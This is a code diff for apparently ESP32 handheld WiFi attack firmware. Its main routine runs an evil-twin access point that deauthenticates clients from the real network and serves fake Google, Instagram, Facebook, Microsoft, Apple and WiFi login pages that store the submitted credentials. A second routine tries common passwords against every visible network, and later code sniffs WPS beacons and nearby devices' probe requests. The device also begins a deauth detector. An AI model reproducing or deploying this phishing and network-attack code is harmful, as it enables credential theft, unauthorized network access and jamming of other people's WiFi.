+  const char *provName = provNames[(prov >= 0 && prov < 6) ? prov : 0];
+
+  t.fillScreen(C_BG);
+  ui.header("PORTAL TEST", true);
+  t.setTextDatum(TL_DATUM);
+  t.setTextColor(C_MUTED, C_BG);
+  t.drawString("starting access point...", 12, 52, 2);
+
+  WiFi.mode(WIFI_OFF);
+  delay(150);
+
+  // APSTA is the important bit: the AP serves the portal while the STA side
+  // injects raw deauth frames. Crucial: park the STA on the target channel.
+  // If the STA sits on channel 1 while the clone is on 6, the radio has to
+  // time-share, the clone's beacons stutter ("AP keeps popping") and every
+  // deauth frame goes out on the wrong channel where the real AP never hears
+  // it. Hydra does exactly this channel pin before starting the twin.
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.setAutoReconnect(false);
+  WiFi.disconnect(false, true);
+
+  wifi_config_t staCfg = {};
+  staCfg.sta.channel = channel;
+  esp_wifi_set_config(WIFI_IF_STA, &staCfg);
+  esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+
+  bool ok = WiFi.softAP(apSsid.c_str(), nullptr, channel, 0, 8);
+  if (ok) {
+    esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    uint8_t prim = 0;
+    wifi_second_chan_t sec = WIFI_SECOND_CHAN_NONE;
+    esp_wifi_get_channel(&prim, &sec);
+    Serial.printf("[PORTAL] channel AP=%u target=%u\n", prim, channel);
+  }
+  if (!ok) {
+    t.fillScreen(C_BG);
+    ui.header("PORTAL TEST", true);
+    t.setTextColor(C_BAD, C_BG);
+    t.drawString("AP start failed.", 12, 60, 2);
+    ui.footer("BOOT = BACK");
+    int x, y;
+    ui.waitTap(x, y, true);
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
+
+  WebServer server(80);
+  DNSServer dns;
+  static String lastPass;
+  static int hits;
+  lastPass = "";
+  hits = 0;
+
+  struct Visitor {
+    uint32_t ip;
+    uint8_t os;
+    uint32_t last;
+  };
+  static Visitor visitors[6];
+  static int visitorCount;
+  visitorCount = 0;
+  memset(visitors, 0, sizeof(visitors));
+
+  auto noteVisitor = [&]() {
+    IPAddress ip = server.client().remoteIP();
+    String ua = server.header("User-Agent");
+    uint8_t os = 0;
+    if (ua.indexOf("Android") >= 0) os = 1;
+    else if (ua.indexOf("iPhone") >= 0 || ua.indexOf("iPad") >= 0) os = 2;
+    else if (ua.indexOf("Windows") >= 0) os = 3;
+    else if (ua.indexOf("Mac OS") >= 0) os = 4;
+    else if (ua.indexOf("Linux") >= 0) os = 5;
+    uint32_t key = (uint32_t)ip;
+    for (int i = 0; i < visitorCount; i++) {
+      if (visitors[i].ip == key) {
+        visitors[i].os = os ? os : visitors[i].os;
+        visitors[i].last = millis();
+        return;
+      }
+    }
+    if (visitorCount < 6) {
+      visitors[visitorCount].ip = key;
+      visitors[visitorCount].os = os;
+      visitors[visitorCount].last = millis();
+      visitorCount++;
+    }
+  };
+
+  String escSsid = htmlEscape(shownSsid);
+
+  bool arabicSsid = false;
+  for (size_t i = 0; i < apSsid.length(); i++) {
+    if ((uint8_t)apSsid[i] > 0x7E) {
+      arabicSsid = true;
+      break;
+    }
+  }
+
+  auto sendWifi = [&](bool bad) {
+    String page = FPSTR(WIFI_PASS_HTML);
+    page.replace("%SSID%", escSsid);
+    page.replace("%ARSTYLE%", arabicSsid ? "block" : "none");
+    page.replace("%ARABIC%",
+                 arabicSsid ? "أدخل كلمة مرور شبكة الواي فاي للمتابعة"
+                            : "");
+    page.replace("%ERRSTYLE%", bad ? "block" : "none");
+    page.replace("%ERRMSG%", bad ? "Incorrect password. Please try again." : "");
+    server.send(200, "text/html", page);
+  };
+
+  auto sendSocial = [&](bool bad) {
+    String page;
+    const char *errMsg = "Invalid email address or password.";
+    switch (prov) {
+      case 0:
+        page = FPSTR(GOOGLE_HTML);
+        errMsg = "Wrong password. Try again or click Forgot password to reset it.";
+        break;
+      case 1:
+        page = FPSTR(INSTAGRAM_HTML);
+        errMsg = "Sorry, your password was incorrect. Please double-check your password.";
+        break;
+      case 2:
+        page = FPSTR(FACEBOOK_HTML);
+        errMsg = "The password you've entered is incorrect.";
+        break;
+      case 3:
+        page = FPSTR(MICROSOFT_HTML);
+        errMsg = "Your account or password is incorrect.";
+        break;
+      case 4:
+        page = FPSTR(APPLE_HTML);
+        errMsg = "Your Apple Account or password is incorrect.";
+        break;
+      default:
+        page = FPSTR(EMAIL_HTML);
+        break;
+    }
+    page.replace("%SSID%", escSsid);
+    page.replace("%ERRSTYLE%", bad ? "block" : "none");
+    page.replace("%ERRMSG%", bad ? errMsg : "");
+    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
+    server.sendHeader("Pragma", "no-cache");
+    server.send(200, "text/html", page);
+  };
+
+  if (mode == 2) {
+    server.on("/", HTTP_GET, [&]() { noteVisitor(); sendSocial(false); });
+    server.on("/social", HTTP_POST, [&]() {
+      noteVisitor();
+      String email = server.arg("email");
+      String pass = server.arg("pass");
+      if (email.length() == 0) email = "(blank)";
+      if (pass.length() == 0) pass = "(blank)";
+      String capture = email + " / " + pass;
+      lastPass = capture;
+      hits++;
+      saveCred(String(provName) + ":" + shownSsid, capture);
+      Serial.printf("[PORTAL] %s | %s\n", provName, capture.c_str());
+      sendSocial(true);
+    });
+  } else {
+    server.on("/", HTTP_GET, [&]() { noteVisitor(); sendWifi(false); });
+    server.on("/login", HTTP_POST, [&]() {
+      noteVisitor();
+      String pass = server.arg("pass");
+      if (pass.length() == 0) pass = "(blank)";
+      lastPass = pass;
+      hits++;
+      saveCred(shownSsid, pass);
+      Serial.printf("[PORTAL] %s | %s\n", shownSsid.c_str(), pass.c_str());
+      sendWifi(true);
+    });
+  }
+
+  server.on("/login", HTTP_GET, [&]() {
+    server.sendHeader("Location", "/", true);
+    server.send(302, "text/plain", "");
+  });
+  server.on("/social", HTTP_GET, [&]() {
+    server.sendHeader("Location", "/", true);
+    server.send(302, "text/plain", "");
+  });
+
+  static const char *captive[] = {
+      "/generate_204", "/gen_204", "/mobile/status.php",
+      "/check_network_status.txt", "/connectivity-check.html",
+      "/hotspot-detect.html", "/library/test/success.html",
+      "/success.txt", "/ncsi.txt", "/connecttest.txt", "/redirect",
+      "/canonical.html", "/portal", "/wpad.dat", "/favicon.ico"};
+  // Android's probe is happiest when the probe URL answers 200 with the
+  // actual login page: it renders that body inside the "Sign in to network"
+  // sheet immediately. A bare 302 makes some builds decide the network has
+  // no internet and skip the sheet entirely, which is exactly the "internet
+  // may not be available" + nothing happens behaviour.
+  auto captiveServe = [&]() {
+    noteVisitor();
+    if (mode == 2) sendSocial(false);
+    else sendWifi(false);
+  };
+  auto redirectPortal = [&]() {
+    server.sendHeader("Location", "http://192.168.4.1/", true);
+    server.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
+    server.sendHeader("Pragma", "no-cache");
+    server.sendHeader("Connection", "close");
+    server.send(302, "text/html", "<html><body>redirect</body></html>");
+  };
+  for (size_t i = 0; i < sizeof(captive) / sizeof(captive[0]); i++) {
+    server.on(captive[i], HTTP_ANY, captiveServe);
+  }
+
+  server.onNotFound(redirectPortal);
+
+  // Hand Android DHCP the AP itself as DNS. Without this some builds keep
+  // using the old resolver and never see the wildcard answer that triggers
+  // the "sign in to network" sheet.
+  esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
+  if (apNetif) {
+    esp_netif_ip_info_t ipInfo;
+    if (esp_netif_get_ip_info(apNetif, &ipInfo) == ESP_OK) {
+      esp_netif_dhcps_stop(apNetif);
+      esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
+                             ESP_NETIF_DOMAIN_NAME_SERVER,
+                             &ipInfo.ip, sizeof(ipInfo.ip));
+      esp_netif_dhcps_start(apNetif);
+    }
+  }
+
+  dns.start(53, "*", WiFi.softAPIP());
+  server.begin();
+
+  bool doDeauth = (mode == 0 && haveTarget);
+  if (doDeauth) startClientSniff(true, target.bssid, channel);
+  uint16_t seq = 0;
+  uint32_t lastDisassoc = 0;
+  uint32_t pauseUntil = 0;
+  int joined = 0;
+  bool disassociating = false;
+  int lastHits = -1;
+  uint32_t lastDraw = 0;
+  const char *modeName = mode == 0 ? "TWIN AP" : (mode == 1 ? "CLONE" : "NEW SSID");
+
+  while (digitalRead(0) == HIGH) {
+    if (ui.touch().pressed()) {
+      while (ui.touch().pressed()) delay(5);
+      break;
+    }
+
+    dns.processNextRequest();
+    server.handleClient();
+
+    // Broadcast deauth only while the clone has zero clients. Once a phone
+    // joins, stop the radio test and hold a four-second quiet window even
+    // if it drops: that kills the join -> in-flight deauth -> retry thrash.
+    if (doDeauth) {
+      wifi_sta_list_t staList;
+      memset(&staList, 0, sizeof(staList));
+      if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) {
+        if (staList.num > 0) {
+          if (joined == 0) pauseUntil = millis() + 4000;
+          joined = staList.num;
+        } else {
+          joined = 0;
+        }
+      }
+      disassociating = (joined == 0 && (int32_t)(millis() - pauseUntil) >= 0);
+    }
+
+    if (doDeauth && disassociating && millis() - lastDisassoc > 150) {
+      lastDisassoc = millis();
+
+      ClientInfo snap[80];
+      int n = copyClients(snap, 80);
+      if (n > 0) {
+        esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+        gSniffCh = channel;
+        for (int i = 0; i < n; i++) {
+          sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
+        }
+      } else {
+        // Nothing associated but still worth nudging: broadcast deauth from
+        // the real BSSID. Cheap, and a few IoT stacks honour it.
+        uint8_t f[26] = {
+            0xC0, 0x00, 0x3a, 0x01,
+            0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+            0xF0, 0xFF, 0x07, 0x00};
+        memcpy(f + 10, target.bssid, 6);
+        memcpy(f + 16, target.bssid, 6);
+        esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false);
+      }
+    }
+
+    if (hits != lastHits || millis() - lastDraw > 1200) {
+      lastHits = hits;
+      lastDraw = millis();
+
+      t.fillRect(0, HEADER_H, W, H - HEADER_H - FOOTER_H, C_BG);
+      t.setTextDatum(TL_DATUM);
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("SSID", 12, 38, 1);
+      t.setTextColor(C_TEXT, C_BG);
+      char sbuf[40];
+      ui.textFit(shownSsid.c_str(), sbuf, sizeof(sbuf), W - 24, 2);
+      t.drawString(sbuf, 12, 50, 2);
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("MODE", 12, 76, 1);
+      t.setTextColor(C_GREEN, C_BG);
+      t.drawString(modeName, 12, 88, 2);
+
+      if (doDeauth) {
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("DISASSOC", 12, 112, 1);
+        t.setTextColor(disassociating ? C_GREEN : C_AMBER, C_BG);
+        t.drawString(disassociating ? "DISASSOC" : "PAUSED", 12, 124, 2);
+
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("JOINED", 190, 112, 1);
+        t.setTextColor(C_TEXT, C_BG);
+        char jb[16];
+        snprintf(jb, sizeof(jb), "%d", joined);
+        t.drawString(jb, 190, 124, 3);
+      } else if (mode == 2) {
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("PROVIDER", 12, 112, 1);
+        t.setTextColor(C_GREEN, C_BG);
+        t.drawString(provName, 12, 124, 2);
+      } else {
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("DISASSOC", 12, 112, 1);
+        t.setTextColor(C_TEXT, C_BG);
+        t.drawString("clone only", 12, 124, 2);
+      }
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("RECORDED", 12, 154, 1);
+      t.setTextColor(C_AMBER, C_BG);
+      char hbuf[20];
+      snprintf(hbuf, sizeof(hbuf), "%d", hits);
+      t.drawString(hbuf, 12, 166, 4);
+
+      t.setTextColor(C_MUTED, C_BG);
+      if (visitorCount > 0) {
+        t.drawString("DEVICES", 12, 190, 1);
+        for (int i = 0; i < visitorCount && i < 2; i++) {
+          static const char *osName[] = {"?", "ANDROID", "IOS", "WINDOWS",
+                                         "MAC", "LINUX"};
+          uint8_t a = (visitors[i].ip >> 24) & 0xFF;
+          uint8_t b = (visitors[i].ip >> 16) & 0xFF;
+          uint8_t c = (visitors[i].ip >> 8) & 0xFF;
+          uint8_t d = visitors[i].ip & 0xFF;
+          uint8_t os = visitors[i].os < 6 ? visitors[i].os : 0;
+          char vb[42];
+          snprintf(vb, sizeof(vb), "%u.%u.%u.%u %s %s", a, b, c, d, osName[os],
+                   joined > 0 ? "JOINED" : "seen");
+          t.setTextColor(joined > 0 ? C_GREEN : C_AMBER, C_BG);
+          t.drawString(vb, 12, 201 + i * 11, 1);
+        }
+      } else {
+        t.drawString("LAST", 12, 190, 1);
+        t.setTextColor(C_TEXT, C_BG);
+        char pbuf[56];
+        ui.textFit(lastPass.length() ? lastPass.c_str() : "-", pbuf,
+                   sizeof(pbuf), W - 24, 1);
+        t.drawString(pbuf, 12, 202, 1);
+      }
+
+      ui.footer("STOP=BOOT/TAP  ANDROID: OPEN 192.168.4.1");
+    }
+
+    delay(2);
+  }
+
+  if (doDeauth) stopClientSniff();
+  server.stop();
+  dns.stop();
+  WiFi.softAPdisconnect(true);
+  WiFi.disconnect(false, true);
+  WiFi.mode(WIFI_OFF);
+  while (digitalRead(0) == LOW) delay(10);
+}
+
+void credTest(UI &ui) {
+  // Fast sweep: the three usual numeric suspects against every visible AP.
+  // 1800 ms per key is enough for the ESP32 to get a clear WL_CONNECT_FAILED
+  // on a wrong key, and it keeps a 10-AP sweep under a minute.
+  static const char *quickKeys[] = {"12345678", "123456789", "1234567890", "password", "11111111"};
+  const int keyCount = sizeof(quickKeys) / sizeof(quickKeys[0]);
+
+  static const char *opts[] = {"RUN SWEEP", "CLEAR FAILED"};
+  int opt = ui.menu("CRED TEST", opts, 2, true);
+  if (opt < 0) {
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
+  Preferences failPrefs;
+  String failed;
+  if (failPrefs.begin("cydpasstest", true)) {
+    failed = failPrefs.getString("fail", "");
+    failPrefs.end();
+  }
+  if (opt == 1) {
+    if (failPrefs.begin("cydpasstest", false)) {
+      failPrefs.remove("fail");
+      failPrefs.end();
+    }
+    TFT_eSPI &ft = ui.tft();
+    ft.fillScreen(C_BG);
+    ui.header("CRED TEST", true);
+    ft.setTextDatum(TL_DATUM);
+    ft.setTextColor(C_GOOD, C_BG);
+    ft.drawString("failed list cleared", 12, 60, 2);
+    ft.setTextColor(C_MUTED, C_BG);
+    ft.drawString("every network is tested again", 12, 86, 1);
+    ui.footer("TAP = BACK");
+    int fx, fy;
+    ui.waitTap(fx, fy, true);
+    return;
+  }
+
+  Net nets[24];
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  t.fillScreen(C_BG);
+  ui.header("CRED SWEEP", true);
+  t.setTextDatum(TL_DATUM);
+  t.setTextColor(C_MUTED, C_BG);
+  t.drawString("Scanning 2.4 GHz...", 12, 48, 2);
+
+  int n = scanNets(nets, 24);
+  if (n == 0) {
+    t.fillScreen(C_BG);
+    ui.header("CRED SWEEP", true);
+    t.setTextColor(C_BAD, C_BG);
+    t.drawString("No networks found.", 12, 60, 2);
+    ui.footer("BOOT = BACK");
+    int x, y;
+    ui.waitTap(x, y, true);
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect(false, true);
+  WiFi.setAutoReconnect(false);
+  delay(100);
+
+  t.fillScreen(C_BG);
+  ui.header("CRED SWEEP", true);
+  t.setTextDatum(TL_DATUM);
+  t.setTextColor(C_MUTED, C_BG);
+  t.drawString("5 common keys x visible APs", 12, 40, 1);
+  ui.footer("BOOT / TAP = STOP");
+
+  bool stop = false;
+  int foundCount = 0;
+  int checked = 0;
+  int skipped = 0;
+
+  auto waitConnect = [&](uint32_t ms) {
+    uint32_t start = millis();
+    while (millis() - start < ms) {
+      wl_status_t st = WiFi.status();
+      if (st == WL_CONNECTED) return true;
+      if (st == WL_CONNECT_FAILED || st == WL_NO_SSID_AVAIL) return false;
+      if (digitalRead(0) == LOW) { stop = true; return false; }
+      delay(25);
+    }
+    return false;
+  };
+
+  for (int ni = 0; ni < n && !stop; ni++) {
+    Net &net = nets[ni];
+    if (net.ssid == "(hidden)") continue;
+    char bkey[13];
+    snprintf(bkey, sizeof(bkey), "%02X%02X%02X%02X%02X%02X", net.bssid[0],
+             net.bssid[1], net.bssid[2], net.bssid[3], net.bssid[4],
+             net.bssid[5]);
+    if (failed.indexOf(bkey) >= 0) {
+      skipped++;
+      continue;
+    }
+    checked++;
+
+    t.fillRect(0, 56, W, H - 56 - FOOTER_H, C_BG);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    char line[40];
+    snprintf(line, sizeof(line), "AP %d / %d", ni + 1, n);
+    t.drawString(line, 12, 60, 1);
+
+    char sbuf[40];
+    ui.textFit(net.ssid.c_str(), sbuf, sizeof(sbuf), W - 24, 2);
+    t.setTextColor(C_TEXT, C_BG);
+    t.drawString(sbuf, 12, 74, 2);
+
+    bool got = false;
+    const char *gotPass = nullptr;
+
+    if (net.open) {
+      t.setTextColor(C_AMBER, C_BG);
+      t.drawString("open ap - trying", 12, 108, 1);
+      WiFi.begin(net.ssid.c_str(), nullptr, net.ch, net.bssid);
+      if (waitConnect(1500)) {
+        got = true;
+        gotPass = "(open)";
+      }
+      WiFi.disconnect(false, true);
+      delay(30);
+    } else {
+      for (int pi = 0; pi < keyCount && !stop && !got; pi++) {
+        t.fillRect(0, 100, W, 54, C_BG);
+        t.setTextColor(C_MUTED, C_BG);
+        char kline[28];
+        snprintf(kline, sizeof(kline), "key %d / %d", pi + 1, keyCount);
+        t.drawString(kline, 12, 102, 1);
+        t.setTextColor(C_AMBER, C_BG);
+        t.drawString(quickKeys[pi], 12, 114, 4);
+
+        WiFi.begin(net.ssid.c_str(), quickKeys[pi], net.ch, net.bssid);
+        if (waitConnect(1800)) {
+          got = true;
+          gotPass = quickKeys[pi];
+        }
+        WiFi.disconnect(false, true);
+        delay(30);
+
+        if (ui.touch().pressed()) {
+          while (ui.touch().pressed()) delay(5);
+          stop = true;
+        }
+      }
+    }
+
+    if (got && gotPass) {
+      foundCount++;
+      saveCred(net.ssid, String(gotPass));
+      Serial.printf("[SWEEP] %s -> %s\n", net.ssid.c_str(), gotPass);
+      t.setTextColor(C_GOOD, C_BG);
+      t.drawString("MATCH", 12, 160, 2);
+      char fbuf[24];
+      snprintf(fbuf, sizeof(fbuf), "found %d", foundCount);
+      t.setTextColor(C_AMBER, C_BG);
+      t.drawString(fbuf, 12, 186, 1);
+      delay(220);
+    } else if (!stop) {
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("no match - marked failed", 12, 160, 1);
+      if (failed.length() < 4000) {
+        if (failed.length()) failed += ",";
+        failed += bkey;
+        if (failPrefs.begin("cydpasstest", false)) {
+          failPrefs.putString("fail", failed);
+          failPrefs.end();
+        }
+      }
+    }
+
+    char fbuf[24];
+    snprintf(fbuf, sizeof(fbuf), "found %d", foundCount);
+    t.setTextColor(C_AMBER, C_BG);
+    t.drawString(fbuf, 12, 208, 1);
+  }
+
+  WiFi.mode(WIFI_OFF);
+
+  t.fillScreen(C_BG);
+  ui.header("CRED SWEEP", true);
+  t.setTextDatum(TL_DATUM);
+  t.setTextColor(stop ? C_AMBER : C_GOOD, C_BG);
+  t.drawString(stop ? "STOPPED" : "SWEEP DONE", 12, 52, 4);
+
+  t.setTextColor(C_MUTED, C_BG);
+  t.drawString("checked", 12, 96, 1);
+  t.setTextColor(C_TEXT, C_BG);
+  char nbuf[20];
+  snprintf(nbuf, sizeof(nbuf), "%d", checked);
+  t.drawString(nbuf, 12, 108, 2);
+
+  t.setTextColor(C_MUTED, C_BG);
+  t.drawString("found", 120, 96, 1);
+  t.setTextColor(C_AMBER, C_BG);
+  char fbuf[20];
+  snprintf(fbuf, sizeof(fbuf), "%d", foundCount);
+  t.drawString(fbuf, 120, 108, 2);
+
+  t.setTextColor(C_MUTED, C_BG);
+  char kbuf[28];
+  snprintf(kbuf, sizeof(kbuf), "skipped failed: %d", skipped);
+  t.drawString(kbuf, 12, 138, 1);
+  t.drawString("matches are in SAVED LOGINS", 12, 152, 1);
+  ui.footer("TAP = BACK");
+  int x, y;
+  ui.waitTap(x, y, true);
+}
+
+// ---------------------------------------------------------------------------
+// WPS scan - sniff beacons and keep APs advertising the WPS vendor IE.
+// ---------------------------------------------------------------------------
+
+namespace {
+portMUX_TYPE gWpsMux = portMUX_INITIALIZER_UNLOCKED;
+
+struct WpsAp {
+  char ssid[33];
+  uint8_t bssid[6];
+  uint8_t ch;
+  int8_t rssi;
+};
+
+WpsAp gWps[24];
+int gWpsFound = 0;
+
+void IRAM_ATTR wpsSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
+  if (type != WIFI_PKT_MGMT) return;
+  const wifi_promiscuous_pkt_t *pkt = (const wifi_promiscuous_pkt_t *)buf;
+  const uint8_t *f = pkt->payload;
+  int len = pkt->rx_ctrl.sig_len;
+  if (len < 38) return;
+  if ((f[0] & 0xF0) != 0x80) return;   // beacon frames only
+
+  uint8_t bssid[6];
+  memcpy(bssid, f + 16, 6);
+
+  char ssid[33] = {0};
+  bool hasWps = false;
+  int pos = 36;
+  while (pos + 2 <= len) {
+    uint8_t id = f[pos];
+    uint8_t elen = f[pos + 1];
+    if (pos + 2 + elen > len) break;
+
+    if (id == 0 && elen > 0 && elen <= 32) {
+      memcpy(ssid, f + pos + 2, elen);
+      ssid[elen] = 0;
+      for (int i = 0; i < elen; i++) {
+        if ((uint8_t)ssid[i] < 0x20 || (uint8_t)ssid[i] > 0x7E) ssid[i] = '.';
+      }
+    }
+
+    if (id == 0xDD && elen >= 4 && f[pos + 2] == 0x00 &&
+        f[pos + 3] == 0x50 && f[pos + 4] == 0xF2 && f[pos + 5] == 0x04) {
+      hasWps = true;
+    }
+    pos += 2 + elen;
+  }
+  if (!hasWps) return;
+
+  portENTER_CRITICAL_ISR(&gWpsMux);
+  for (int i = 0; i < gWpsFound; i++) {
+    if (memcmp(gWps[i].bssid, bssid, 6) == 0) {
+      gWps[i].rssi = (int8_t)pkt->rx_ctrl.rssi;
+      portEXIT_CRITICAL_ISR(&gWpsMux);
+      return;
+    }
+  }
+  if (gWpsFound < 24) {
+    WpsAp &ap = gWps[gWpsFound];
+    memcpy(ap.bssid, bssid, 6);
+    memcpy(ap.ssid, ssid, sizeof(ap.ssid));
+    ap.ch = (uint8_t)pkt->rx_ctrl.channel;
+    ap.rssi = (int8_t)pkt->rx_ctrl.rssi;
+    gWpsFound++;
+  }
+  portEXIT_CRITICAL_ISR(&gWpsMux);
+}
+}  // namespace
+
+void wpsScan(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  while (true) {
+    portENTER_CRITICAL(&gWpsMux);
+    gWpsFound = 0;
+    memset(gWps, 0, sizeof(gWps));
+    portEXIT_CRITICAL(&gWpsMux);
+
+    t.fillScreen(C_BG);
+    ui.header("WPS SCAN", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    t.drawString("Sniffing beacons for WPS IE...", 12, 44, 1);
+    t.drawString("BOOT = STOP", 12, 58, 1);
+
+    WiFi.mode(WIFI_STA);
+    WiFi.disconnect();
+    delay(120);
+
+    wifi_promiscuous_filter_t filter;
+    filter.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
+    esp_wifi_set_promiscuous_filter(&filter);
+    esp_wifi_set_promiscuous_rx_cb(wpsSniffer);
+    esp_wifi_set_promiscuous(true);
+
+    uint32_t start = millis();
+    uint32_t lastDraw = 0;
+    while (millis() - start < 15000 && digitalRead(0) == HIGH) {
+      if (ui.touch().pressed()) {
+        while (ui.touch().pressed()) delay(5);
+        break;
+      }
+
+      int ch = 1 + ((millis() - start) / 600) % 13;
+      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+
+      if (millis() - lastDraw > 250) {
+        lastDraw = millis();
+        portENTER_CRITICAL(&gWpsMux);
+        int found = gWpsFound;
+        portEXIT_CRITICAL(&gWpsMux);
+
+        t.fillRect(0, 80, W, 60, C_BG);
+        t.setTextDatum(TL_DATUM);
+        t.setTextColor(C_GREEN, C_BG);
+        char buf[32];
+        snprintf(buf, sizeof(buf), "channel %d", ch);
+        t.drawString(buf, 12, 82, 2);
+        t.setTextColor(C_AMBER, C_BG);
+        snprintf(buf, sizeof(buf), "%d WPS APs", found);
+        t.drawString(buf, 12, 106, 2);
+      }
+      delay(40);
+    }
+
+    esp_wifi_set_promiscuous(false);
+    esp_wifi_set_promiscuous_rx_cb(nullptr);
+    while (digitalRead(0) == LOW) delay(10);
+
+    WpsAp results[24];
+    int count;
+    portENTER_CRITICAL(&gWpsMux);
+    count = gWpsFound;
+    memcpy(results, gWps, sizeof(WpsAp) * count);
+    portEXIT_CRITICAL(&gWpsMux);
+
+    t.fillScreen(C_BG);
+    ui.header("WPS SCAN", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    char head[40];
+    snprintf(head, sizeof(head), "%d WPS-enabled APs", count);
+    t.drawString(head, 12, 40, 1);
+
+    if (count == 0) {
+      t.setTextColor(C_BAD, C_BG);
+      t.drawString("No WPS APs found.", 12, 68, 2);
+    }
+
+    int top = 58;
+    int rowH = 30;
+    int visible = (H - top - FOOTER_H) / rowH;
+    for (int i = 0; i < count && i < visible; i++) {
+      int y = top + i * rowH;
+      uint16_t bg = (i & 1) ? C_PANEL : C_BG;
+      t.fillRect(0, y, W, rowH - 1, bg);
+
+      char ssid[40];
+      ui.textFit(results[i].ssid[0] ? results[i].ssid : "(hidden)", ssid,
+                 sizeof(ssid), W - 124, 2);
+
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_TEXT, bg);
+      t.drawString(ssid, 10, y + 2, 2);
+
+      t.setTextDatum(TR_DATUM);
+      t.setTextColor(C_AMBER, bg);
+      char right[20];
+      snprintf(right, sizeof(right), "ch%u %d", results[i].ch, results[i].rssi);
+      t.drawString(right, W - 10, y + 2, 2);
+    }
+
+    ui.footer("TAP = RESCAN      BOOT = BACK");
+
+    int x, y;
+    bool got = ui.waitTap(x, y, true);
+    if (!got || (x < 48 && y < HEADER_H)) {
+      WiFi.mode(WIFI_OFF);
+      return;
+    }
+  }
+}
+
+// ---------------------------------------------------------------------------
+// Passive recon: probe requests, channel density, deauth detector
+// ---------------------------------------------------------------------------
+namespace {
+portMUX_TYPE gReconMux = portMUX_INITIALIZER_UNLOCKED;
+
+struct ProbeDev {
+  uint8_t mac[6];
+  char ssid[24];
+  int8_t rssi;
+  uint32_t last;
+};
+ProbeDev gProbes[40];
+volatile int gProbeCount = 0;
+volatile uint32_t gProbeFrames = 0;
+
+volatile uint32_t gChFrames[14] = {0};
+
+volatile uint32_t gDeauthCount = 0;
+volatile uint32_t gDisassocCount = 0;
+struct IdsEvent {
+  uint8_t src[6];
+  uint8_t dst[6];
+  uint8_t ch;
+  uint8_t kind;
+  uint32_t at;
+};
+IdsEvent gIds[8];
+volatile int gIdsTotal = 0;
+
+void IRAM_ATTR probeCb(void *buf, wifi_promiscuous_pkt_type_t type) {
+  if (type != WIFI_PKT_MGMT) return;
+  const wifi_promiscuous_pkt_t *pkt = (const wifi_promiscuous_pkt_t *)buf;
+  const uint8_t *f = pkt->payload;
+  int len = pkt->rx_ctrl.sig_len;
+  if (len < 24) return;
+  if ((f[0] & 0xF0) != 0x40) return;             // probe request only
+  const uint8_t *mac = f + 10;
+  if (mac[0] & 1) return;
+
+  char ss[24] = "";
+  int pos = 24;
+  while (pos + 2 <= len) {
+    uint8_t id = f[pos];
+    uint8_t el = f[pos + 1];
+    if (pos + 2 + el > len) break;
+    if (id == 0) {
+      int c = el > 23 ? 23 : el;
+      memcpy(ss, f + pos + 2, c);
+      ss[c] = 0;
+      break;
+    }
+    pos += 2 + el;
+  }
+
+  int8_t rssi = (int8_t)pkt->rx_ctrl.rssi;
+  uint32_t now = millis();
+  portENTER_CRITICAL_ISR(&gReconMux);
+  gProbeFrames++;
+  for (int i = 0; i < gProbeCount; i++) {
+    if (memcmp(gProbes[i].mac, mac, 6) == 0) {
+      gProbes[i].rssi = rssi;
+      gProbes[i].last = now;
+      if (ss[0]) {
+        strncpy(gProbes[i].ssid, ss, sizeof(gProbes[i].ssid) - 1);
+        gProbes[i].ssid[sizeof(gProbes[i].ssid) - 1] = 0;
+      }
+      portEXIT_CRITICAL_ISR(&gReconMux);
+      return;
+    }
+  }
+  if (gProbeCount < 40) {
+    ProbeDev &d = gProbes[gProbeCount];
+    memcpy(d.mac, mac, 6);
+    strncpy(d.ssid, ss, sizeof(d.ssid) - 1);
+    d.ssid[sizeof(d.ssid) - 1] = 0;
+    d.rssi = rssi;
+    d.last = now;
+    gProbeCount++;
+  }
+  portEXIT_CRITICAL_ISR(&gReconMux);
+}
+
+void IRAM_ATTR chanCb(void *buf, wifi_promiscuous_pkt_type_t type) {
+  const wifi_promiscuous_pkt_t *pkt = (const wifi_promiscuous_pkt_t *)buf;
+  uint8_t ch = pkt->rx_ctrl.channel;
+  if (ch >= 1 && ch <= 13) {
+    portENTER_CRITICAL_ISR(&gReconMux);
+    gChFrames[ch]++;
+    portEXIT_CRITICAL_ISR(&gReconMux);
+  }
+}
+
+void IRAM_ATTR idsCb(void *buf, wifi_promiscuous_pkt_type_t type) {
